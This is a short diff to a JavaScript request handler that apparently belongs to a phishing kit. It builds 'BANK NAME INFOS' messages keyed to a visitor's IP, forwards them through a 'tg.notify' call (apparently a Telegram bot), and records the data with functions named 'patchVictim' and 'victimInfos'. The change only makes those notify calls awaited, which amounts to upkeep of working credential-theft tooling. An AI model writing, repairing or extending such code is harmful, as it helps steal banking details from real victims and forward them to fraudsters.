@@ -173,7 +173,7 @@ async function post(req, res, S) {
     S.bname_prefix = prefix;
 
     const message = '/-- BANK NAME INFOS --/' + ip + '\r\nBank name : ' + (f.bname || '') + '\r\n/-- END BANK NAME INFOS --/\r\n';
-    tg.notify(req, message, ip);
+    await tg.notify(req, message, ip);
 
     await store.mergeResults(ip, { Bank: f.bname || '' });
     await store.patchVictim(ip, { bnk: prefix });
@@ -204,7 +204,7 @@ async function post(req, res, S) {
   const result = step.result(f, S, infos);
 
   const body = message + (step.infos ? victimInfos(req, ip) : '');
-  tg.notify(req, body, ip);
+  await tg.notify(req, body, ip);
 
   if (result && result[0]) {
     await store.mergeResults(ip, { [result[0]]: result[1] });
